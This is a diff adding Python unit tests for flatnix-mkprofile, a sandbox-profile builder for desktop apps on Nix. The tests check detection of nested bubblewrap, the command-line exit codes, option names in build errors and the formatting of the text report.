+        from types import SimpleNamespace
+
+        class P(W.Plan):
+            def __init__(self):
+                self.policy = policy
+
+            def override_entries(self, g):
+                return entries
+
+            def other_bubblewrap(self, g):
+                return other
+
+            def inner_sandbox_policy(self, g):
+                return None
+
+            def is_gecko(self, g):
+                return False
+
+            def user_namespaces(self, g):
+                return False
+
+        g = SimpleNamespace(
+            app_id="io.example.Other",
+            passthrough=None,
+            res={"matched": matched, "method": "flathub" if matched else "strict"},
+            inner=None,
+            evidence=[],
+        )
+        P().check_group_policy(g)
+        return g
+
+    def test_warning_only_when_wrapped(self):
+        # The build warning says the app is sandboxed by flatnix: not for a
+        # group a later rule passes through (defaultPolicy = "unsandboxed")
+        why = ["io.example.Other.desktop: app/bin/app is a script that runs bwrap"]
+        err = io.StringIO()
+        with contextlib.redirect_stderr(err):
+            g = self._policy([], why, policy="unsandboxed", matched=False)
+        self.assertEqual(g.passthrough, "unmatched")
+        self.assertNotIn("another tool's bubblewrap", err.getvalue())
+        err = io.StringIO()
+        with contextlib.redirect_stderr(err):
+            g = self._policy([], why)
+        self.assertIsNone(g.passthrough)
+        self.assertIn("another tool's bubblewrap", err.getvalue())
+        self.assertNotIn("allowUserNamespaces", err.getvalue())
+
+    def test_detection_never_unsandboxes(self):
+        # The signal comes from the package's own files: on its own it must
+        # not take the app out of flatnix's sandbox. The group stays
+        # wrapped, with the evidence for the report's CHECK.
+        why = ["io.example.Other.desktop: app/bin/app is a script that runs bwrap"]
+        g = self._policy([], why)
+        self.assertIsNone(g.passthrough)
+        self.assertEqual(g.other_bwrap, why)
+        # only the configuration passes it through (apps.<name>.enable = false)
+        g = self._policy([("other", {"enable": False})], why)
+        self.assertEqual(g.passthrough, "disabled")
+
+    def test_report_check(self):
+        from flatnix_mkprofile.cli import GROUP_KEYS, _row_lines
+
+        self.assertIn("otherBubblewrap", GROUP_KEYS)
+        g = {
+            "appId": "io.example.Other",
+            "method": "flathub",
+            "source": "flathub",
+            "pname": "other",
+            "otherBubblewrap": [
+                "io.example.Other.desktop: app/bin/app is a script that runs bwrap"
+            ],
+        }
+        row = {
+            "package": "other-1",
+            "pname": "other",
+            "decision": "wrapped",
+            "reason": None,
+            "groups": [g],
+        }
+        text = "\n".join(_row_lines(row))
+        self.assertIn(
+            "CHECK: starts another tool's bubblewrap sandbox (io.example.Other.desktop:"
+            " app/bin/app is a script that runs bwrap); sandboxed by flatnix, where that"
+            " bubblewrap cannot start:",
+            text,
+        )
+        self.assertIn("apps.other.enable = false", text)
+        # allowUserNamespaces keeps the mount calls bubblewrap needs blocked
+        # (the nsnomount seccomp variant): not a way to run it
+        self.assertNotIn("allowUserNamespaces", text)
+        self.assertNotIn("the other tool's policy applies", text)
+
+
+def report_entries(text):
+    """report.txt with each logical line on one line: a line indented by 2,
+    6 or 8+ columns (a wrapped continuation, or a group's CHECK/NOTE line)
+    joins the line above it with one space (tests/vm/helpers.py
+    report_entries does the same)."""
+    out = []
+    for ln in text.splitlines():
+        ind = len(ln) - len(ln.lstrip(" "))
+        if out and ln.strip() and (ind in (2, 6) or ind >= 8):
+            out[-1] += " " + ln.strip()
+        else:
+            out.append(ln)
+    return out
+
+
+class CliCommandLine(unittest.TestCase):
+    """flatnix-mkprofile's own command line: --help and --version on stdout
+    with exit 0, usage errors with exit 125 (as flatnix-run)."""
+
+    def run_main(self, *argv, env=None):
+        from unittest import mock
+
+        from flatnix_mkprofile.cli import main
+
+        out, err = io.StringIO(), io.StringIO()
+        environ = {k: v for k, v in os.environ.items() if k != "NIX_ATTRS_JSON_FILE"}
+        with (
+            mock.patch.dict(os.environ, env or environ, clear=True),
+            contextlib.redirect_stdout(out),
+            contextlib.redirect_stderr(err),
+        ):
+            rc = main(list(argv))
+        return rc, out.getvalue(), err.getvalue()
+
+    def test_help(self):
+        from flatnix_mkprofile.cli import COMMANDS
+
+        for flag in ("-h", "--help"):
+            rc, out, err = self.run_main(flag)
+            self.assertEqual((rc, err), (0, ""))
+            lines = out.splitlines()
+            for c in COMMANDS:
+                # one line per subcommand
+                self.assertEqual(
+                    len([ln for ln in lines if ln.startswith(f"  flatnix-mkprofile {c} ")]), 1, c
+                )
+        # `<subcommand> --help` before $NIX_ATTRS_JSON_FILE is read
+        for c in COMMANDS:
+            rc, out, err = self.run_main(c, "--help")
+            self.assertEqual((rc, err), (0, ""), c)
+            self.assertTrue(out.startswith(f"usage: flatnix-mkprofile {c} "), out)
+            self.assertEqual(len(out.splitlines()), 1, out)
+
+    def test_version(self):
+        from flatnix_mkprofile import VERSION
+
+        self.assertEqual(self.run_main("--version"), (0, f"flatnix-mkprofile {VERSION}\n", ""))
+
+    def test_usage_errors(self):
+        rc, out, err = self.run_main()
+        self.assertEqual((rc, out), (125, ""))
+        self.assertIn("flatnix-mkprofile report ", err)
+        rc, out, err = self.run_main("nosuch")
+        self.assertEqual((rc, out), (125, ""))
+        self.assertIn("unknown subcommand 'nosuch'", err)
+        # builders take no arguments: refused before $NIX_ATTRS_JSON_FILE
+        for c in ("wrap", "wrap-cli", "report"):
+            rc, out, err = self.run_main(c, "extra")
+            self.assertEqual((rc, out), (125, ""), c)
+            self.assertIn(f"flatnix-mkprofile {c}: unexpected argument 'extra'", err)
+        self.assertEqual(self.run_main("classify", "x")[0], 125)
+        self.assertEqual(self.run_main("check-profile")[0], 125)
+        self.assertEqual(self.run_main("check-profile", "--schema")[0], 125)
+        with self.assertRaises(SystemExit) as cm, contextlib.redirect_stderr(io.StringIO()):
+            self.run_main("fhs-launchers", "--rootfs", "/x")
+        self.assertEqual(cm.exception.code, 125)
+        # a builder without its attributes still says why
+        with self.assertRaises(SystemExit) as cm:
+            self.run_main("report")
+        self.assertIn("NIX_ATTRS_JSON_FILE is not set", str(cm.exception.code))
+
+
+class OptionNames(unittest.TestCase):
+    """Build errors and the report name a per-app setting after where it
+    came from (spec.origin, set by modules/wrap.nix and lib/wrapPackage.nix)."""
+
+    def plan(self, origin, overrides):
+        p, g = DisplayPolicyLayer.plan(self, overrides=overrides)
+        if origin is not None:
+            p.spec["origin"] = origin
+        return p, g
+
+    def error(self, origin, overrides):
+        p, g = self.plan(origin, overrides)
+        with self.assertRaises(W.BuildError) as cm:
+            p.build_permissions(g)
+        return str(cm.exception)
+
+    def test_option_name(self):
+        p, _g = self.plan(None, {})
+        self.assertEqual(p.option_name("fake", "permissions"), "apps.fake.permissions")
+        self.assertEqual(p.option_name("fake"), "apps.fake")
+        p, _g = self.plan({"apps": "security.flatnix.apps"}, {})
+        self.assertEqual(p.option_name("fake", "x11"), "security.flatnix.apps.fake.x11")
+        direct = {"key": "fake", "via": "flatnix.lib.wrapPackage", "alsoOverride": False}
+        p, _g = self.plan({"apps": "overrides", "direct": direct}, {})
+        self.assertEqual(
+            p.option_name("fake", "permissions"), "flatnix.lib.wrapPackage argument permissions"
+        )
+        self.assertEqual(p.option_name("fake"), "flatnix.lib.wrapPackage arguments")
+        # another key: the function's `overrides`
+        self.assertEqual(
+            p.option_name("org.example.Fake", "spawn"), "overrides.org.example.Fake.spawn"
+        )
+        p, _g = self.plan({"apps": "overrides", "direct": direct | {"alsoOverride": True}}, {})
+        self.assertEqual(
+            p.option_name("fake", "permissions"),
+            "flatnix.lib.wrapPackage argument permissions or overrides.fake.permissions",
+        )
+
+    def test_build_errors(self):
+        bad = {"fake": {"permissions": ["--share=nonsense"]}}
+        self.assertTrue(
+            self.error(None, bad).startswith("apps.fake.permissions (fake-1.0): invalid finish-arg")
+        )
+        self.assertTrue(
+            self.error({"apps": "security.flatnix.apps"}, bad).startswith(
+                "security.flatnix.apps.fake.permissions (fake-1.0): invalid finish-arg"
+            )
+        )
+        lib = {"apps": "overrides", "direct": {"key": "fake", "via": "flatnix.lib.wrapPackage"}}
+        self.assertTrue(
+            self.error(lib, bad).startswith(
+                "flatnix.lib.wrapPackage argument permissions (fake-1.0): invalid finish-arg"
+            )
+        )
+        env = {"fake": {"envPassthrough": ["1BAD"]}}
+        self.assertTrue(
+            self.error(lib, env).startswith("flatnix.lib.wrapPackage argument envPassthrough:")
+        )
+        bind = {"fake": {"extraBinds": [{"src": "relative"}]}}
+        self.assertTrue(
+            self.error({"apps": "security.flatnix.apps"}, bind).startswith(
+                "security.flatnix.apps.fake.extraBinds (fake-1.0):"
+            )
+        )
+
+    def test_report_labels(self):
+        # the grants the report marks name the option the same way
+        p, g = self.plan(
+            {"apps": "security.flatnix.apps"},
+            {"fake": {"permissions": ["--filesystem=~/shared:create"]}},
+        )
+        p.build_permissions(g)
+        self.assertEqual(
+            g.user_home_grants,
+            [{"grant": "~/shared:create", "option": "security.flatnix.apps.fake.permissions"}],
+        )
+
+
+class ReportText(unittest.TestCase):
+    """report.txt (cli.report_text): summary first, packages that need a
+    look first, packages without a GUI entry as a count, wrapped lines,
+    one section header style."""
+
+    @staticmethod
+    def group(app_id, **kw):
+        return {
+            "appId": app_id,
+            "method": "metainfo",
+            "source": "flathub",
+            "layers": ["flathub:" + app_id],
+            "hostTheming": True,
+        } | kw
+
+    def rows(self):
+        def row(name, decision, reason=None, groups=(), **kw):
+            return {
+                "package": name,
+                "pname": name.rsplit("-", 1)[0],
+                "decision": decision,
+                "reason": reason,
+                "groups": list(groups),
+            } | kw
+
+        strict = self.group(
+            "org.flatnix.unknown", method="synthesized", source="strict", layers=["strict"]
+        )
+        return [
+            row("good-1.0", "wrapped", groups=[self.group("org.example.Good")]),
+            row("tool-1.0", "passthrough", "no-gui-entry"),
+            row("unknown-1.0", "wrapped", groups=[strict]),
+            row("vim-9.0", "not-wrapped", "builtin-exclude"),
+            row("shadow-4.0", "passthrough", "no-gui-entry"),
+            row("shadow-4.0", "passthrough", "no-gui-entry"),
+            row("broken-1.0", "error", "cannot tell which program these launchers start"),
+            row(
+                "systemd-1",
+                "passthrough",
+                "system-component:share/polkit-1/actions",
+                unsandboxedGui=[],
+            ),
+            row(
+                "wide-1.0",
+                "wrapped",
+                groups=[self.group("org.example.Wide", broadGrants=["host"], hostTheming=False)],
+            ),
+            row("good-1.0", "wrapped", groups=[self.group("org.example.Good")]),
+        ]
+
+    def test_layout(self):
+        from flatnix_mkprofile.cli import REPORT_LEGEND, REPORT_WIDTH, report_text
+
+        text = report_text(self.rows(), spawn={"available": True, "status": "on"})
+        lines = text.splitlines()
+        # the Spawn line and a blank line, then the summary
+        self.assertEqual(lines[:2], ["Spawn: on", ""])
+        self.assertEqual(
+            lines[2],
+            "Summary: sandboxed 3 (2 need a look), not sandboxed 2, skipped 2"
+            " (no GUI entry), errors 1",
+        )
+        self.assertEqual(text.count("\nLegend:\n"), 1)
+        for x in REPORT_LEGEND:
+            self.assertLessEqual(len(x), REPORT_WIDTH, x)
+        heads = [ln for ln in lines if ln.startswith("===")]
+        self.assertEqual(
+            heads,
+            [
+                "=== Need a look ===",
+                "=== Sandboxed ===",
+                "=== Not sandboxed ===",
+                "=== Host theming ===",
+            ],
+        )
+        for ln in lines:
+            self.assertLessEqual(len(ln), REPORT_WIDTH, ln)
+        sec = {}
+        cur = None
+        for ln in report_entries(text):
+            if ln.startswith("=== "):
+                cur = ln
+                sec[cur] = []
+            elif cur and ln and not ln.startswith("("):
+                sec[cur].append(ln)
+        # CHECK/NOTE packages and errors first, in their order
+        look = [ln.split()[0] for ln in sec["=== Need a look ==="] if not ln.startswith(" ")]
+        self.assertEqual(look, ["unknown-1.0", "broken-1.0", "wide-1.0"])
+        self.assertIn(
+            "    org.flatnix.unknown                      method=synthesized source=strict"
+            " CHECK: unknown app sandboxed with the strict profile (no network, no bus names,"
+            " no host files): grant permissions with apps.unknown.permissions or exclude it",
+            sec["=== Need a look ==="],
+        )
+        wide = "    org.example.Wide                         method=metainfo    source=flathub"
+        self.assertIn(
+            wide + " CHECK: not meaningfully sandboxed: host reaches the raw session bus",
+            "\n".join(sec["=== Need a look ==="]),
+        )
+        # a package listed twice is shown once
+        self.assertEqual(
+            sec["=== Sandboxed ==="],
+            [
+                "good-1.0                                 wrapped",
+                "    org.example.Good                         method=metainfo    source=flathub",
+            ],
+        )
+        self.assertEqual(
+            sec["=== Not sandboxed ==="],
+            [
+                "vim-9.0                                  not-wrapped  builtin-exclude",
+                "systemd-1                                passthrough"
+                "  system-component:share/polkit-1/actions",
+                "2 packages without a GUI entry (passthrough no-gui-entry): not listed here,"
+                " report.json lists them",
+            ],
+        )
+        self.assertNotIn("tool-1.0", text)
+        self.assertEqual(
+            sec["=== Host theming ==="],
+            ["    on: org.example.Good org.flatnix.unknown", "    off:org.example.Wide"],
+        )
+
+    def test_wrap_line(self):
+        from flatnix_mkprofile.cli import wrap_line
+
+        self.assertEqual(wrap_line("    short"), ["    short"])
+        long = "        CHECK: " + " ".join(["word"] * 40)
+        got = wrap_line(long)
+        self.assertGreater(len(got), 1)
+        self.assertTrue(all(len(x) <= 100 for x in got), got)
+        self.assertTrue(all(x.startswith("          word") for x in got[1:]), got)
+        self.assertEqual(report_entries("\n".join(["    g", *got])), ["    g " + long.strip()])
+        # a word longer than the width is not split
+        self.assertEqual(wrap_line("    " + "x" * 120), ["    " + "x" * 120])
+
+    def test_included_reports(self):
+        from flatnix_mkprofile.cli import report_text
+
+        hm = report_text(self.rows()[:2])
+        text = report_text(self.rows()[:1], included=[("Home Manager user alice", hm)])
+        self.assertEqual(text.count("Legend:"), 1)
+        tail = text.split("\n=== Home Manager user alice ===\n", 1)[1]
+        self.assertTrue(tail.startswith("Summary: sandboxed 1, not sandboxed 0, skipped 1"), tail)
+        self.assertIn("=== Sandboxed ===", tail)
+
+    def test_desktop_component_needs_a_look(self):
+        from flatnix_mkprofile.cli import report_text
+
+        evidence = ["share/dbus-1/services/org.example.Shell.service"]
+        row = {
+            "package": "shell-1.0",
+            "pname": "shell",
+            "decision": "passthrough",
+            "reason": "desktop-component",
+            "groups": [],
+            "unsandboxedGui": [],
+            "desktopComponents": [{"owner": "shell-1.0", "evidence": evidence}],
+        }
+        comp = [{"package": "shell-1.0", "owner": "shell-1.0", "evidence": evidence}]
+        text = report_text([row], components=comp)
+        self.assertTrue(
+            text.startswith(
+                "Summary: sandboxed 0, not sandboxed 1 (1 need a look), skipped 0 (no GUI entry)\n"
+            ),
+            text,
+        )
+        look = text.split("=== Need a look ===", 1)[1].split("\n=== ", 1)[0]
+        self.assertIn("shell-1.0", look)
+        self.assertNotIn("=== Not sandboxed ===", text)
+
+    def test_empty(self):
+        from flatnix_mkprofile.cli import report_text
+
+        text = report_text([])
+        self.assertTrue(
+            text.startswith("Summary: sandboxed 0, not sandboxed 0, skipped 0 (no GUI entry)\n")
+        )
+        self.assertNotIn("===", text)
+
+    def test_error_and_system_component_checks(self):
+        from flatnix_mkprofile.cli import report_text
+
+        rows = self.rows()
+        rows[7]["unsandboxedGui"] = ["org.example.Settings.desktop"]
+        text = report_text(rows)
+        self.assertIn("not sandboxed 2 (1 need a look)", text.splitlines()[0])
+        look = text.split("=== Need a look ===", 1)[1].split("=== Sandboxed ===", 1)[0]
+        self.assertIn("systemd-1", look)
+        self.assertIn("broken-1.0                               error        cannot tell", look)
 
 
 if __name__ == "__main__":
